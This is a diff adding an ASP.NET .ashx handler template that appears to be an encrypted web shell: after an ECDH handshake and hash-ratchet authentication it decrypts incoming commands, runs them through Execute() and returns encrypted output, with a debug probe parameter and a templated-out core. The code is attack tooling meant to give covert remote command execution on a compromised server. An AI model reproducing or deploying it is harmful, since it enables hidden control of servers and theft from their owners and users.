@@ -1,0 +1,97 @@
+<%@ WebHandler Language="C#" Class="AspartameAshxMagicV2" %>
+<%@ Import Namespace="System" %>
+<%@ Import Namespace="System.IO" %>
+<%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Web" %>
+<%@ Import Namespace="System.Collections.Generic" %>
+<%@ Import Namespace="System.Security.Cryptography" %>
+<%@ Import Namespace="System.CodeDom.Compiler" %>
+<%@ Import Namespace="Microsoft.CSharp" %>
+<%@ Assembly Name="System.Core" %>
+<%@ Assembly Name="Microsoft.CSharp" %>
+
+// One-time-DH + hash ratchet channel. Only DH public values go on the wire.
+// The chain lives in a static Dictionary (per handler class); no files.
+public class AspartameAshxMagicV2 : IHttpHandler {
+{{DOTNET_MAGIC_CORE}}
+
+// ---- main ----
+
+public void ProcessRequest(HttpContext ctx) {
+    try {
+        if (ctx.Request.QueryString["aspdbg"] == "1") { ctx.Response.ContentType = "text/plain"; ctx.Response.Write("TOKEN=1"); return; }
+        byte[] key = B64D(KEY_B64);
+        if (key.Length != 32) { ctx.Response.StatusCode = 500; return; }
+        byte[] frame = B64D(Encoding.UTF8.GetString(ReadAll(ctx.Request.InputStream)).Trim());
+        if (frame.Length < 24) { ctx.Response.StatusCode = 400; return; }
+
+        lock (Sync) {
+            long now = Now();
+
+            // Handshake: R(16) || C(256) || T(4)
+            if (frame.Length == 85) {
+                byte[] r = Slice(frame, 0, 16);
+                byte[] c = Slice(frame, 16, 65);
+                byte[] tag = Slice(frame, 81, 4);
+                if (Eq(tag, Tag(key, "aspa-hs0", r, c))) {
+                    byte[] s; byte[] z;
+                    try {
+                        using (ECDiffieHellmanCng srv = new ECDiffieHellmanCng(CngKey.Create(CngAlgorithm.ECDiffieHellmanP256)))
+                        using (CngKey peer = Import(c)) { s = Pub(srv); z = srv.DeriveKeyMaterial(peer); }
+                    } catch { ctx.Response.StatusCode = 400; return; }
+                    byte[] r2 = RandomBytes(16);
+                    byte[] knew = Mix(key, Root(z, key, c, s, r, r2));
+                    St cur; Map.TryGetValue("s", out cur); if (cur != null) Wipe(cur);
+                    Map["s"] = new St(knew, (byte[])knew.Clone(), 0, now, false);
+                    Emit(ctx.Response, Concat(r2, s, Tag(key, "aspa-hs1", r2, s)));
+                    return;
+                }
+            }
+
+            if (!PadOk(frame.Length)) { ctx.Response.StatusCode = 400; return; }
+            St st;
+            if (!Map.TryGetValue("s", out st) || st == null) { ctx.Response.StatusCode = 440; return; }
+            if (TagOk(frame, st.Cur, "aspa-cmd")) {
+                if (st.Uses + 1 >= MaxUses || now - st.Ts > TTL) { ctx.Response.StatusCode = 440; return; }
+                byte[] plain = Open(frame, st.Cur, "aspa-cmd");
+                if (plain == null) { ctx.Response.StatusCode = 400; return; }
+                string output;
+                try { output = Execute(plain); } catch (Exception ex) { output = "ERROR:" + ex.Message; }
+                byte[] resp = Build(st.Cur, "aspa-rsp", Str(output));
+                if (resp == null) { ctx.Response.StatusCode = 500; return; }
+                byte[] next = Step(st.Cur);
+                St ns = new St(next, st.Cur, st.Uses + 1, now, false);
+                if (st.Prev != null) Array.Clear(st.Prev, 0, st.Prev.Length);
+                Map["s"] = ns;
+                Emit(ctx.Response, resp);
+                return;
+            }
+
+            if (st.Prev != null && TagOk(frame, st.Prev, "aspa-cmd")) {
+                if (st.PrevUsed) { ctx.Response.StatusCode = 440; return; }
+                byte[] plain = Open(frame, st.Prev, "aspa-cmd");
+                if (plain == null) { ctx.Response.StatusCode = 400; return; }
+                string output;
+                try { output = Execute(plain); } catch (Exception ex) { output = "ERROR:" + ex.Message; }
+                byte[] resp = Build(st.Prev, "aspa-rsp", Str(output));
+                if (resp == null) { ctx.Response.StatusCode = 500; return; }
+                Map["s"] = new St(st.Cur, st.Prev, st.Uses, now, true);
+                Emit(ctx.Response, resp);
+                return;
+            }
+            ctx.Response.StatusCode = 400;
+        }
+    } catch (Exception) {
+        ctx.Response.Clear();
+        ctx.Response.StatusCode = 500;
+    }
+}
+
+private static void Emit(HttpResponse resp, byte[] frame) {
+    resp.ContentType = "text/plain; charset=utf-8";
+    resp.Write(B64E(frame));
+    resp.Flush();
+}
+
+    public bool IsReusable { get { return false; } }
+}
